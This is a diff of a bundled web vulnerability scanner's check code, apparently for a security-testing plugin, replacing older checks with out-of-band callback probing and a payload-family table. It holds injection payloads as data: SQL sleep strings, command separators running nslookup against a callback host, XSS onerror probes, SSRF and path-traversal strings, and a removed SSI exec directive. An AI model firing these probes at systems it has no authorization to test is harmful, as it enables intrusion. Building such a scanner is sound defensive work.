-          if (context.config.allowCrawling && (contentType.includes("html") || contentType.includes("xml") || contentType.includes("javascript") || /\.(?:js|mjs)(?:\?|$)/i.test(path)) && (candidate.depth ?? 0) < state.maxDepth) {
+          if ((contentType.includes("html") || contentType.includes("xml") || contentType.includes("javascript") || /\.(?:js|mjs)(?:\?|$)/i.test(path)) && (candidate.depth ?? 0) < state.maxDepth) {
             const remaining = Math.max(0, state.crawlCap - nextState.candidates.filter((item) => item.source === "html" || item.source === "javascript" || item.source === "sitemap.xml").length);
             const known = new Set(nextState.candidates.map((item) => item.path));
             const fromBody = contentType.includes("html") ? [
@@ -4771,21 +5188,6 @@ ${signature}
   };
 });
 
-// packages/backend/src/utils/parameters.ts
-function extractParameters2(context) {
-  return extractParameters(context.target.request);
-}
-function extractReflectedParameters(context) {
-  const responseBody = context.target.response?.getBody()?.toText();
-  return extractParameters(context.target.request, {
-    reflected: true,
-    responseBody
-  });
-}
-function hasParameters(target) {
-  return createTargetAccessor(target).hasParameters();
-}
-
 // packages/backend/src/checks/email-header-injection/index.ts
 var EMAIL_PARAM_NAMES = [
   "email",
@@ -5133,7 +5535,7 @@ function parseLinks(html, basePath) {
     const path = resolvePath(basePath, rawPath ?? "");
     if (path === void 0 || query === void 0) continue;
     const params = new URLSearchParams(query);
-    for (const [name, value] of params.entries()) {
+    for (const [name] of params.entries()) {
       const fields = {};
       params.forEach((v, k) => fields[k] = v);
       points.push({ method: "GET", path, fields, target: name, origin: "link" });
@@ -5569,115 +5971,6 @@ ${unique.join("\n")}
     dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
     initState: () => ({}),
     when: (target) => target.response !== void 0
-  };
-});
-
-// packages/backend/src/checks/outdated-server/index.ts
-var RULES2 = [
-  {
-    product: /Apache\/(2\.2\.\d+)/i,
-    always: true,
-    severity: Severity.MEDIUM,
-    note: "Apache httpd 2.2.x reached end-of-life in 2017-12 and receives no security fixes."
-  },
-  {
-    product: /Apache\/(2\.0\.\d+)/i,
-    always: true,
-    severity: Severity.HIGH,
-    note: "Apache httpd 2.0.x is end-of-life and has multiple known RCE/DoS CVEs."
-  },
-  {
-    product: /Apache\/2\.4\.(\d+)/i,
-    below: "58",
-    severity: Severity.LOW,
-    note: "Apache httpd 2.4 below 2.4.58 is affected by several disclosed CVEs; update to the latest 2.4.x."
-  },
-  {
-    product: /nginx\/1\.(\d+)\./i,
-    below: "22",
-    severity: Severity.LOW,
-    note: "nginx below 1.22 is outdated; review for disclosed CVEs and update."
-  },
-  {
-    product: /PHP\/(5\.\d+\.\d+)/i,
-    always: true,
-    severity: Severity.HIGH,
-    note: "PHP 5.x is end-of-life (since 2019) with many unpatched vulnerabilities."
-  },
-  {
-    product: /PHP\/(7\.[0-4]\.\d+)/i,
-    always: true,
-    severity: Severity.MEDIUM,
-    note: "PHP 7.0-7.4 are end-of-life; upgrade to a supported 8.x release."
-  },
-  {
-    product: /OpenSSL\/(1\.0\.\d+)/i,
-    always: true,
-    severity: Severity.HIGH,
-    note: "OpenSSL 1.0.x is end-of-life (Heartbleed-era line); upgrade to 3.x."
-  },
-  {
-    product: /(?:IIS|Microsoft-IIS)\/([67]\.\d+)/i,
-    always: true,
-    severity: Severity.MEDIUM,
-    note: "Microsoft IIS 6/7 is end-of-life and runs on unsupported Windows Server versions."
-  },
-  {
-    product: /Tomcat\/([78]\.\d+\.\d+)/i,
-    always: true,
-    severity: Severity.MEDIUM,
-    note: "Apache Tomcat 7/8 lines are end-of-life; upgrade to a supported release."
-  }
-];
-function minorBelow(version, below) {
-  const n = parseInt(version.split(".").pop() ?? "0", 10);
-  return n < parseInt(below, 10);
-}
-var outdated_server_default = defineCheck(({ step }) => {
-  step("inspect", (state, context) => {
-    const response = context.target.response;
-    if (response === void 0) return done({ state });
-    const banners = [
-      response.getHeader("Server")?.[0],
-      response.getHeader("X-Powered-By")?.[0],
-      response.getHeader("X-AspNet-Version")?.[0]
-    ].filter((v) => v !== void 0 && v !== "");
-    const findings = [];
-    const flagged = /* @__PURE__ */ new Set();
-    for (const banner of banners) {
-      for (const rule of RULES2) {
-        const m = rule.product.exec(banner);
-        if (m === null) continue;
-        const version = m[1] ?? "";
-        const hit = rule.always === true || rule.below !== void 0 && minorBelow(version, rule.below);
-        if (!hit) continue;
-        const key = m[0];
-        if (flagged.has(key)) continue;
-        flagged.add(key);
-        findings.push({
-          name: `Outdated / end-of-life software: ${m[0]}`,
-          description: `The server advertises \`${banner}\`. ${rule.note}
-
-Running unsupported software means newly disclosed vulnerabilities will not be patched by the vendor.`,
-          severity: rule.severity,
-          correlation: { requestID: context.target.request.getId(), locations: [] }
-        });
-      }
-    }
-    return done({ findings, state });
-  });
-  return {
-    metadata: {
-      id: "outdated-server",
-      name: "Outdated / EOL Software Version",
-      description: "Fingerprints Server / X-Powered-By headers and flags end-of-life or known-vulnerable software versions (Nikto-style)",
-      type: "passive",
-      tags: [Tags.INFRASTRUCTURE, Tags.INFORMATION_DISCLOSURE, Tags.FRAMEWORK],
-      severities: [Severity.HIGH, Severity.MEDIUM, Severity.LOW],
-      aggressivity: { minRequests: 0, maxRequests: 0 }
-    },
-    dedupeKey: keyStrategy().withHost().withPort().build(),
-    initState: () => ({})
   };
 });
 
@@ -6181,130 +6474,392 @@ var sqli_boolean_blind_default = defineCheck(({ step }) => {
   };
 });
 
-// packages/backend/src/checks/ssi-injection/index.ts
-var EXEC_MARKER = "SSIMARKER7731";
-var PAYLOADS2 = [
-  {
-    payload: `<!--#exec cmd="echo ${EXEC_MARKER}" -->`,
-    kind: "exec",
-    severity: Severity.CRITICAL
-  },
-  {
-    payload: `<!--#echo var="DATE_LOCAL" -->`,
-    kind: "echo",
-    severity: Severity.HIGH
-  },
-  {
-    payload: `<!--#printenv -->`,
-    kind: "printenv",
-    severity: Severity.HIGH
+// packages/backend/src/services/oob/types.ts
+var defaultOobFetch = async (url, init2) => globalThis.fetch(url, init2);
+async function pollEventsSince(provider, config, zone, timestamp, match = () => true) {
+  const deadline = Date.now() + Math.max(0, config.pollTimeoutMs);
+  while (true) {
+    const remaining = Math.max(0, deadline - Date.now());
+    let timer;
+    const events = await Promise.race([
+      provider.eventsSince(zone, timestamp),
+      new Promise((resolve) => {
+        timer = setTimeout(() => resolve([]), remaining);
+      })
+    ]).finally(() => {
+      if (timer) clearTimeout(timer);
+    });
+    const matching = events.filter(match);
+    if (matching.length > 0 || Date.now() >= deadline) return matching;
+    const delay = Math.min(1e3, deadline - Date.now());
+    if (delay <= 0) return [];
+    await new Promise((resolve) => setTimeout(resolve, delay));
   }
-];
-var DATE_SIGNATURE = /\b(Mon|Tue|Wed|Thu|Fri|Sat|Sun)[a-z]*,?\s/;
-var PRINTENV_SIGNATURE = /(DOCUMENT_ROOT|SERVER_SOFTWARE|HTTP_HOST|SERVER_NAME)=/;
-var ssi_injection_default = defineCheck(({ step }) => {
-  step("findParameters", (state, context) => {
-    const testParams = extractParameters2(context);
-    if (testParams.length === 0) {
-      return done({ state });
-    }
-    return continueWith({
-      nextStep: "testParam",
-      state: {
-        ...state,
-        testParams,
-        currentParamIndex: 0
-      }
+}
+function uniqueHost(prefix, testID, zone, nonce = randomHex(6)) {
+  const label = `${prefix.toLowerCase().replace(/[^a-z0-9-]/g, "-").replace(/-+/g, "-")}-${nonce}`;
+  return `${label}-${testID.toLowerCase().replace(/[^a-z0-9-]/g, "-").replace(/-+/g, "-")}.${zone}`.replace(/\.+/g, ".");
+}
+function eventTime(value) {
+  const iso = value.replace(" ", "T");
+  return Date.parse(/(?:Z|[+-]\d\d:?\d\d)$/i.test(iso) ? iso : `${iso}Z`);
+}
+function parseEvents(value, since) {
+  if (typeof value !== "object" || value === null) return [];
+  const object = value;
+  const list = Array.isArray(object.data) ? object.data : Array.isArray(object.events) ? object.events : [];
+  const events = [];
+  for (const item of list) {
+    if (typeof item !== "object" || item === null) continue;
+    const event = item;
+    if (event.type !== "dns" || typeof event.hostname !== "string" || typeof event.created_at !== "string") continue;
+    const createdAt = eventTime(event.created_at);
+    if (!Number.isFinite(createdAt)) continue;
+    events.push({ type: "dns", hostname: event.hostname.toLowerCase().replace(/\.$/, ""), createdAt });
+  }
+  return events.filter((event) => event.createdAt >= since - 5e3);
+}
+function retryAfterMs(value) {
+  if (!value) return 6e4;
+  const seconds = Number(value);
+  if (Number.isFinite(seconds)) return Math.max(1e3, Math.min(seconds * 1e3, 6e4));
+  const date = Date.parse(value);
+  return Number.isFinite(date) ? Math.max(1e3, Math.min(date - Date.now(), 6e4)) : 6e4;
+}
+
+// packages/backend/src/services/oob/dnshook.ts
+var DnshookProvider = class {
+  zone;
+  config;
+  apiKey;
+  fetch;
+  now;
+  sleep;
+  createNonce;
+  constructor(config, options = {}) {
+    this.config = config;
+    this.zone = config.zones[0] ?? "";
+    Object.defineProperty(this, "apiKey", { value: options.apiKey, enumerable: false });
+    this.fetch = options.fetch ?? defaultOobFetch;
+    this.now = options.now ?? Date.now;
+    this.sleep = options.sleep ?? ((ms) => new Promise((resolve) => setTimeout(resolve, ms)));
+    this.createNonce = options.createNonce ?? (() => Math.random().toString(16).slice(2, 8));
+  }
+  createUniqueHost(prefix, testID) {
+    return uniqueHost(prefix, testID, this.config.zones[0] ?? "", this.createNonce());
+  }
+  async healthCheck(zone) {
+    const host = uniqueHost("hc", "control", zone, this.createNonce());
+    const since = this.now();
+    const response = await this.fetch(`https://cloudflare-dns.com/dns-query?name=${encodeURIComponent(host)}&type=A`, {
+      headers: { Accept: "application/dns-json" }
     });
+    if (response.status !== 200) return false;
+    const events = await this.eventsSince(zone, since);
+    return events.some((event) => event.hostname === host);
+  }
+  async eventsSince(zone, timestamp) {
+    const token = zone.toLowerCase().replace(/\.dnshook\.site$/, "");
+    if (!/^[a-f0-9-]{36}$/.test(token)) throw new Error("Invalid DNSHook zone");
+    const headers = { Accept: "application/json" };
+    if (this.apiKey) headers["Api-Key"] = this.apiKey;
+    const response = await this.fetch(`https://webhook.site/token/${token}/requests?sorting=newest&per_page=${this.config.maxEvents}`, { headers });
+    if (response.status === 429) {
+      const delay = retryAfterMs(response.headers.get("Retry-After"));
+      await this.sleep(delay);
+      return [];
+    }
+    if (response.status !== 200) return [];
+    return parseEvents(await response.json(), timestamp);
+  }
+};
+
+// packages/backend/src/services/oob/generic-json.ts
+var GenericJsonProvider = class {
+  zone;
+  config;
+  fetch;
+  sleep;
+  createNonce;
+  constructor(config, options = {}) {
+    const sample = new URL(config.callbackApiUrl.replaceAll("{zone}", "example.org"));
+    const local = ["localhost", "127.0.0.1", "[::1]"].includes(sample.hostname);
+    if (sample.protocol !== "https:" && !(sample.protocol === "http:" && local)) {
+      throw new Error("The callback API must use HTTPS or HTTP on localhost");
+    }
+    this.config = config;
+    this.zone = config.zones[0] ?? "";
+    this.fetch = options.fetch ?? defaultOobFetch;
+    this.sleep = options.sleep ?? ((ms) => new Promise((resolve) => setTimeout(resolve, ms)));
+    this.createNonce = options.createNonce ?? (() => Math.random().toString(16).slice(2, 8));
+  }
+  createUniqueHost(prefix, testID) {
+    return uniqueHost(prefix, testID, this.config.zones[0] ?? "", this.createNonce());
+  }
+  async healthCheck(zone) {
+    const host = uniqueHost("hc", "control", zone, this.createNonce());
+    const events = await this.eventsSince(zone, Date.now());
+    return events.some((event) => event.hostname === host);
+  }
+  async eventsSince(zone, timestamp) {
+    const response = await this.fetch(this.config.callbackApiUrl.replaceAll("{zone}", encodeURIComponent(zone)), {
+      headers: { Accept: "application/json" }
+    });
+    if (response.status === 429) {
+      await this.sleep(retryAfterMs(response.headers.get("Retry-After")));
+      return [];
+    }
+    if (response.status !== 200) return [];
+    return parseEvents(await response.json(), timestamp);
+  }
+};
+
+// packages/backend/src/services/oob/index.ts
+var provisioning = /* @__PURE__ */ new WeakMap();
+async function provisionDnshookZone(fetch2, apiKey) {
+  const headers = { Accept: "application/json", "Content-Type": "application/json" };
+  if (apiKey) headers["Api-Key"] = apiKey;
+  const response = await fetch2("https://webhook.site/token", {
+    method: "POST",
+    headers,
+    body: JSON.stringify({ default_status: 200, default_content: "", default_content_type: "text/plain", expiry: 604800, request_limit: 1e3, actions: false })
   });
-  step("testParam", async (state, context) => {
-    if (state.testParams.length === 0 || state.currentParamIndex >= state.testParams.length) {
-      return done({ state });
-    }
-    const currentParam = state.testParams[state.currentParamIndex];
-    if (currentParam === void 0) {
-      return done({ state });
-    }
-    const advance = () => continueWith({
-      nextStep: "testParam",
-      state: {
-        ...state,
-        currentParamIndex: state.currentParamIndex + 1
-      }
+  if (response.status < 200 || response.status >= 300) throw new Error(`Unable to provision DNSHook token: HTTP ${response.status}`);
+  const body = await response.json();
+  if (typeof body.uuid !== "string" || !/^[a-f0-9-]{36}$/i.test(body.uuid)) throw new Error("DNSHook provisioning returned an invalid token");
+  return `${body.uuid.toLowerCase()}.dnshook.site`;
+}
+function createOobProvider(config, options = {}) {
+  if (config.provider === "generic-json") return Promise.resolve(new GenericJsonProvider(config, options));
+  const existing = provisioning.get(config);
+  if (existing) return existing;
+  const pending = (async () => {
+    const fetch2 = options.fetch ?? defaultOobFetch;
+    const apiKey = options.apiKey;
+    const zones = config.zones.length > 0 ? config.zones : [await provisionDnshookZone(fetch2, apiKey)];
+    return new DnshookProvider({ ...config, zones }, { ...options, fetch: fetch2, apiKey });
+  })();
+  provisioning.set(config, pending);
+  void pending.catch(() => provisioning.delete(config));
+  return pending;
+}
+
+// packages/backend/src/checks/_shared/oob-check.ts
+function createOobCheck(config, providerFactory = createOobProvider) {
+  return defineCheck(({ step }) => {
+    step("findParameters", (state, context) => {
+      const params = extractParameters2(context);
+      if (params.length === 0) return done({ state });
+      return continueWith({ nextStep: "healthCheck", state: { ...state, params, currentParamIndex: 0, host: "" } });
     });
-    for (const p of PAYLOADS2) {
-      const testValue = currentParam.value + p.payload;
-      const { request, response } = await context.sdk.requests.send(
-        currentParam.inject(testValue)
+    step("healthCheck", async (state, context) => {
+      const configMotor = context.config.motor;
+      const provider = await providerFactory(configMotor.oob);
+      if (!await provider.healthCheck(provider.zone)) return done({ state });
+      const host = provider.createUniqueHost(config.id, config.id);
+      return continueWith({ nextStep: "sendProbe", state: { ...state, host } });
+    });
+    step("sendProbe", async (state, context) => {
+      const param = state.params[state.currentParamIndex];
+      if (!param) return done({ state });
+      const provider = await providerFactory(context.config.motor.oob);
+      const { request } = await context.sdk.requests.send(param.inject(config.payload(state.host)));
+      const events = await pollEventsSince(
+        provider,
+        context.config.motor.oob,
+        provider.zone,
+        Date.now() - 5e3,
+        (event) => event.hostname === state.host
       );
-      const body = response?.getBody()?.toText();
-      if (body === void 0) continue;
-      const rawPayloadPresent = body.includes(p.payload);
-      if (rawPayloadPresent) continue;
-      let confirmed = false;
-      let evidence = "";
-      if (p.kind === "exec") {
-        if (body.includes(EXEC_MARKER)) {
-          confirmed = true;
-          evidence = `Command output marker \`${EXEC_MARKER}\` was echoed by the server.`;
-        }
-      } else if (p.kind === "echo") {
-        if (DATE_SIGNATURE.test(body)) {
-          confirmed = true;
-          evidence = "The DATE_LOCAL variable was expanded to a server date string.";
-        }
-      } else if (p.kind === "printenv") {
-        if (PRINTENV_SIGNATURE.test(body)) {
-          confirmed = true;
-          evidence = "Server environment variables were expanded in the response.";
-        }
-      }
-      if (confirmed) {
+      if (events.some((event) => event.hostname === state.host)) {
         return done({
-          findings: [
-            {
-              name: (p.kind === "exec" ? "Server-Side Includes RCE in parameter '" : "Server-Side Includes Injection in parameter '") + currentParam.name + "'",
-              description: `Parameter \`${currentParam.name}\` in ${currentParam.source} is vulnerable to Server-Side Includes (SSI) injection. The injected directive was evaluated by the server.
+          findings: [{
+            name: `${config.name} in parameter '${param.name}'`,
+            description: `${config.oracle}
 
-${evidence}
-
-**Payload used:**
-\`\`\`
-${p.payload}
-\`\`\`${p.kind === "exec" ? "\n\n\u26A0\uFE0F The `exec` directive indicates command execution (Remote Code Execution)." : ""}`,
-              severity: p.severity,
-              correlation: {
-                requestID: request.getId(),
-                locations: []
-              }
-            }
-          ],
+Callback host: ${state.host}
+Request ID: ${request.getId()}
+Negative control: no matching callback is required for a negative result; absence remains inconclusive.`,
+            severity: config.severity,
+            validationStatus: "validated",
+            correlation: { requestID: request.getId(), locations: [] }
+          }],
           state
         });
       }
-    }
-    return advance();
+      return continueWith({
+        nextStep: "nextParameter",
+        state: { ...state, currentParamIndex: state.currentParamIndex + 1 }
+      });
+    });
+    step("nextParameter", (state) => done({ state }));
+    return {
+      metadata: {
+        id: config.id,
+        name: config.name,
+        description: config.description,
+        type: "active",
+        tags: config.tags,
+        severities: [config.severity],
+        aggressivity: { minRequests: 2, maxRequests: 3 },
+        requiredCapabilities: ["oob"]
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
+      initState: () => ({ params: [], currentParamIndex: 0, host: "" }),
+      when: (target) => hasParameters(target)
+    };
   });
+}
+
+// packages/backend/src/payloads/families/injection.ts
+var INJECTION_FAMILIES = [
+  { id: "sqli-error", baseValues: ["'", '"', "1 OR 1=1", "1 OR 1=2"], risk: "medium", oracle: "Differential SQL error or stable boolean result", negativeControl: "Original value and false condition", maxRequests: 24 },
+  { id: "sqli-time", baseValues: ["' OR SLEEP(5)--", "' OR SLEEP(0)--", "'; SELECT pg_sleep(5)--", "'; WAITFOR DELAY '0:0:5'--"], risk: "medium", oracle: "Dose-response delay in repeated requests", negativeControl: "Zero-delay and original baseline", maxRequests: 12 },
+  { id: "ssti", baseValues: ["{{1337*1331}}", "${1337*1331}", "<%= 1337*1331 %>", "#{1337*1331}"], risk: "medium", oracle: "Calculated 1779547 without raw template", negativeControl: "Escaped literal expression", maxRequests: 16 },
+  { id: "command", baseValues: [";echo MARK", "|echo MARK", "$(echo MARK)", "`echo MARK`"], risk: "high", oracle: "Unique command marker or OOB interaction", negativeControl: "Separator removed and nonexistent command", maxRequests: 16 },
+  { id: "xss", baseValues: ["<b>MARK</b>", '"onfocus=alert(1) x="', "<img src=x onerror=alert(1)>", "<svg/onload=alert(1)>"], risk: "medium", oracle: "Inert execution in isolated browser", negativeControl: "Escaped output without execution", maxRequests: 16 },
+  { id: "ssrf", baseValues: ["http://OOB/", "http://127.0.0.1/", "http://[::1]/", "http://2130706433/"], risk: "high", oracle: "Unique OOB DNS or HTTP interaction", negativeControl: "Invalid URL and allowlisted public endpoint", maxRequests: 16 },
+  { id: "nosql", baseValues: ['{"$ne":null}', "user[$ne]=", '{"$gt":""}', "user[$regex]=^adm"], risk: "medium", oracle: "Stable logical differential", negativeControl: "Unknown operator and false condition", maxRequests: 16 },
+  { id: "traversal", baseValues: ["../../../CANARY", "..%2f..%2fCANARY", "....//....//CANARY", "..%c0%afCANARY"], risk: "high", oracle: "Synthetic canary outside the permitted directory in lab", negativeControl: "Public file inside the permitted directory", maxRequests: 12 }
+];
+var FAMILY_IDS = INJECTION_FAMILIES.map((family) => family.id);
+
+// packages/backend/src/checks/_definitions/core.ts
+var payloadFamily = (id) => INJECTION_FAMILIES.find((family) => family.id === id);
+function result2(input, name, description, severity, validationStatus) {
   return {
-    metadata: {
-      id: "ssi-injection",
-      name: "Server-Side Includes Injection",
-      description: "Detects SSI injection by confirming server-side evaluation of injected directives (exec/echo/printenv) while the raw directive is absent",
-      type: "active",
-      tags: [Tags.SSI, Tags.INJECTION, Tags.RCE],
-      severities: [Severity.CRITICAL, Severity.HIGH],
-      aggressivity: {
-        minRequests: 1,
-        maxRequests: "Infinity"
-      }
-    },
-    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
-    initState: () => ({
-      testParams: [],
-      currentParamIndex: 0
-    }),
-    when: (target) => hasParameters(target)
+    name,
+    description,
+    severity,
+    validationStatus,
+    correlation: { requestID: input.requestID, locations: [] }
   };
+}
+function authDifferential(input, family) {
+  const success = /"(?:authenticated|success|isAdmin|role)"\s*:\s*(?:true|"admin")/i.test(input.body) && !/"(?:authenticated|success|isAdmin|role)"\s*:\s*(?:true|"admin")/i.test(input.baselineBody);
+  if (success) {
+    return result2(input, `${family} authorization differential in parameter '${input.param.name}'`, `A privileged response appeared only after the probe. Negative control: original value did not produce the privileged response.`, Severity.HIGH, "validated");
+  }
+  const parserError = /MongoError|CastError|NamingException|XPathException|InvalidClassException|unserialize\(\)|UnpicklingError/i;
+  if (parserError.test(input.body) && !parserError.test(input.baselineBody)) {
+    return result2(input, `${family} parser signal in parameter '${input.param.name}'`, `A parser-specific error appeared only after the probe. This is a candidate, not validation of exploitation.`, Severity.LOW, "suspected");
+  }
+  return void 0;
+}
+var ssrfOobCheck = createSsrfOobCheck();
+function createSsrfOobCheck(providerFactory) {
+  return createOobCheck({
+    id: "ssrf-detection",
+    name: "Server-Side Request Forgery (OOB)",
+    description: "Confirms SSRF only through a unique OOB interaction",
+    tags: [Tags.SSRF],
+    severity: Severity.HIGH,
+    payload: (host) => `http://${host}/`,
+    oracle: "A unique callback host was resolved after the probe, confirming a server-side request."
+  }, providerFactory);
+}
+var xxeDetection = createDifferentialCheck({
+  id: "xxe-detection",
+  name: "XML External Entity expansion",
+  description: "Detects entity expansion with an inert marker before any external entity test",
+  tags: [Tags.XXE],
+  severities: [Severity.HIGH],
+  payloads: [`<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x "\xA7MARK">]><r>&x;</r>`],
+  evaluate: (input) => input.body.includes(input.marker) && !input.baselineBody.includes(input.marker) ? result2(input, `XXE entity expansion in parameter '${input.param.name}'`, `The marker was expanded by the XML parser instead of returned literally.`, Severity.HIGH, "validated") : void 0
+});
+var sqliTimeCheck = createDifferentialCheck({
+  id: "time-based-multi-sqli",
+  name: "Time-Based Blind SQL Injection",
+  description: "Requires dose-response delay above the measured baseline",
+  tags: [Tags.SQLI],
+  severities: [Severity.HIGH],
+  payloads: ["' OR SLEEP(0)--", "' OR SLEEP(5)--", "' OR SLEEP(10)--"],
+  family: payloadFamily("sqli-time"),
+  evaluate: (input) => !input.payload.includes("SLEEP(0)") && input.timeDelta >= (input.context.config.motor?.timingThresholdMs ?? 4500) ? result2(input, `Time-based blind SQL injection in parameter '${input.param.name}'`, `The response exceeded the baseline by ${input.timeDelta}ms, above the configured threshold.`, Severity.HIGH, "validated") : void 0
+});
+var commandInjectionAdvanced = createOobCheck({
+  id: "command-injection-advanced",
+  name: "OS Command Injection (OOB)",
+  description: "Confirms command execution through a unique OOB lookup",
+  tags: [Tags.COMMAND_EXECUTION, Tags.RCE],
+  severity: Severity.CRITICAL,
+  payload: (host) => `; nslookup ${host}`,
+  oracle: "A unique DNS lookup followed the command separator, confirming command execution."
+});
+var sstiCheck = createDifferentialCheck({
+  id: "ssti-advanced",
+  name: "Server-Side Template Injection",
+  description: "Distinguishes template evaluation from literal reflection",
+  tags: [Tags.SSTI],
+  severities: [Severity.HIGH],
+  payloads: ["{{1337*1331}}"],
+  family: payloadFamily("ssti"),
+  evaluate: (input) => input.body.includes("1779547") && !input.body.includes("{{1337*1331}}") && !input.baselineBody.includes("1779547") ? result2(input, `SSTI in parameter '${input.param.name}'`, `The expression was calculated by the server instead of returned literally.`, Severity.HIGH, "validated") : void 0
+});
+var insecureDeserialization = createDifferentialCheck({
+  id: "insecure-deserialization",
+  name: "Deserialization parser differential",
+  description: "Treats serialization markers and parser errors as candidates until an OOB gadget proves more",
+  tags: [Tags.DESERIALIZATION],
+  severities: [Severity.LOW, Severity.HIGH],
+  payloads: ["AAAA_CORRUPT_SERIALIZED"],
+  evaluate: (input) => authDifferential(input, "Deserialization")
+});
+var nosqlCheck = createDifferentialCheck({
+  id: "nosql-injection",
+  name: "NoSQL Injection",
+  description: "Uses operator and type differentials with a false control",
+  tags: [Tags.NOSQL],
+  severities: [Severity.LOW, Severity.HIGH],
+  payloads: ['{"$ne":null}'],
+  family: payloadFamily("nosql"),
+  evaluate: (input) => authDifferential(input, "NoSQL")
+});
+var ldapInjection = createDifferentialCheck({
+  id: "ldap-injection",
+  name: "LDAP Injection",
+  description: "Detects logical LDAP differentials instead of parser errors alone",
+  tags: [Tags.LDAP],
+  severities: [Severity.LOW, Severity.HIGH],
+  payloads: ["' or '1'='1"],
+  evaluate: (input) => authDifferential(input, "LDAP")
+});
+var xpathInjection = createDifferentialCheck({
+  id: "xpath-injection",
+  name: "XPath Injection",
+  description: "Detects logical XPath differentials instead of parser errors alone",
+  tags: [Tags.XPATH],
+  severities: [Severity.LOW, Severity.HIGH],
+  payloads: ["' or '1'='1"],
+  evaluate: (input) => authDifferential(input, "XPath")
+});
+var ssiInjection = createDifferentialCheck({
+  id: "ssi-injection",
+  name: "Server-Side Includes Injection",
+  description: "Requires evaluated SSI marker output instead of payload reflection",
+  tags: [Tags.SSI],
+  severities: [Severity.HIGH],
+  payloads: ['<!--#echo var="\xA7MARK"-->'],
+  evaluate: (input) => input.body.includes(input.marker) && !input.body.includes("<!--#echo") && !input.baselineBody.includes(input.marker) ? result2(input, `SSI evaluation in parameter '${input.param.name}'`, `The marker was produced by SSI evaluation rather than literal reflection.`, Severity.HIGH, "validated") : void 0
+});
+var pathTraversalAdvanced = createDifferentialCheck({
+  id: "path-traversal-advanced",
+  name: "Path Traversal canary",
+  description: "Uses only a synthetic canary to prove path escape in lab",
+  tags: [Tags.INPUT_VALIDATION],
+  severities: [Severity.HIGH],
+  payloads: ["../../../\xA7MARK"],
+  family: payloadFamily("traversal"),
+  verify: (input) => input.body.includes(input.marker) && !input.baselineBody.includes(input.marker) ? result2(input, `Path traversal canary in parameter '${input.param.name}'`, `A synthetic canary outside the intended directory was returned. No target file is read by this check.`, Severity.HIGH, "validated") : void 0
+});
+var failOpenCheck = createDifferentialCheck({
+  id: "fail-open",
+  name: "Exceptional Conditions and Fail-open",
+  description: "Detects authorization changes caused by duplicate keys or malformed input",
+  tags: [Tags.ERROR_HANDLING],
+  severities: [Severity.HIGH],
+  payloads: ['{"role":"user","role":"admin"}'],
+  evaluate: (input) => authDifferential(input, "Fail-open")
 });
 
 // packages/backend/src/checks/subdomain-takeover-dns/index.ts
@@ -6409,7 +6964,7 @@ function hasAuth(request) {
 }
 var unauth_api_access_default = defineCheck(({ step }) => {
   step("prepare", (state, context) => {
-    const { request, response } = context.target;
+    const { response } = context.target;
     if (response === void 0) {
       return done({ state });
     }
@@ -6473,222 +7028,6 @@ This indicates authentication is not enforced server-side \u2014 a broken authen
     dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
     when: (target) => hasAuth(target.request),
     initState: () => ({ baselineStatus: 0, baselineLength: 0 })
-  };
-});
-
-// packages/backend/src/checks/verbose-error-disclosure/index.ts
-var STACK_SIGNATURES = [
-  "Traceback (most recent call last)",
-  "at java.",
-  "System.NullReferenceException",
-  "at System.",
-  "Microsoft .NET Framework",
-  "Fatal error:",
-  "Stack trace:",
-  "org.springframework",
-  "com.mysql.jdbc",
-  "ActiveRecord::",
-  "at Object.<anonymous>",
-  "/usr/local/lib/",
-  "undefined method",
-  "NoMethodError",
-  '.py", line',
-  "Exception in thread",
-  "goroutine ",
-  "panic:",
-  "Warning: include(",
-  "on line "
-];
-var verbose_error_disclosure_default = defineCheck(({ step }) => {
-  step("checkErrors", (state, context) => {
-    const { response, request } = context.target;
-    if (response === void 0) {
-      return done({ state });
-    }
-    const body = response.getBody()?.toText();
-    if (body === void 0 || body.length === 0) {
-      return done({ state });
-    }
-    for (const signature of STACK_SIGNATURES) {
-      if (body.includes(signature)) {
-        return done({
-          findings: [
-            {
-              name: "Verbose Error / Stack Trace Disclosure",
-              description: `The response body contains a server-side stack trace or verbose error message, which can reveal framework versions, file paths, and internal logic useful for further attacks.
-
-**Signature detected:**
-\`\`\`
-${signature}
-\`\`\`
-
-**Remediation:** Disable debug/verbose error output in production and return generic error pages.`,
-              severity: Severity.MEDIUM,
-              correlation: { requestID: request.getId(), locations: [] }
-            }
-          ],
-          state
-        });
-      }
-    }
-    return done({ state });
-  });
-  return {
-    metadata: {
-      id: "verbose-error-disclosure",
-      name: "Verbose Error / Stack Trace Disclosure",
-      description: "Detects server-side stack traces and verbose error messages in responses that leak framework, path, and version information",
-      type: "passive",
-      tags: [Tags.INFORMATION_DISCLOSURE, Tags.ERROR_HANDLING, Tags.DEBUG],
-      severities: [Severity.MEDIUM],
-      aggressivity: {
-        minRequests: 0,
-        maxRequests: 0
-      }
-    },
-    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
-    initState: () => ({}),
-    when: (target) => target.response !== void 0
-  };
-});
-
-// packages/backend/src/checks/xpath-injection/index.ts
-var ERROR_PAYLOADS = ["'", '"', "*/*", "count(//*)", "' or 1=1 or ''='"];
-var ERROR_SIGNATURES2 = [
-  "XPathException",
-  "MS.Internal.Xml",
-  "Unknown error in XPath",
-  "org.apache.xpath",
-  "xmlXPathEval",
-  "SimpleXMLElement::xpath",
-  "xpath_eval",
-  "Expression must evaluate to a node-set",
-  "A closing bracket expected",
-  "javax.xml.xpath"
-];
-function bodyLength2(text) {
-  return text === void 0 ? -1 : text.length;
-}
-var xpath_injection_default = defineCheck(({ step }) => {
-  step("findParameters", (state, context) => {
-    const testParams = extractParameters2(context);
-    if (testParams.length === 0) {
-      return done({ state });
-    }
-    return continueWith({
-      nextStep: "testParam",
-      state: {
-        ...state,
-        testParams,
-        currentParamIndex: 0
-      }
-    });
-  });
-  step("testParam", async (state, context) => {
-    if (state.testParams.length === 0 || state.currentParamIndex >= state.testParams.length) {
-      return done({ state });
-    }
-    const currentParam = state.testParams[state.currentParamIndex];
-    if (currentParam === void 0) {
-      return done({ state });
-    }
-    const advance = () => continueWith({
-      nextStep: "testParam",
-      state: {
-        ...state,
-        currentParamIndex: state.currentParamIndex + 1
-      }
-    });
-    const originalBody = context.target.response?.getBody()?.toText() ?? void 0;
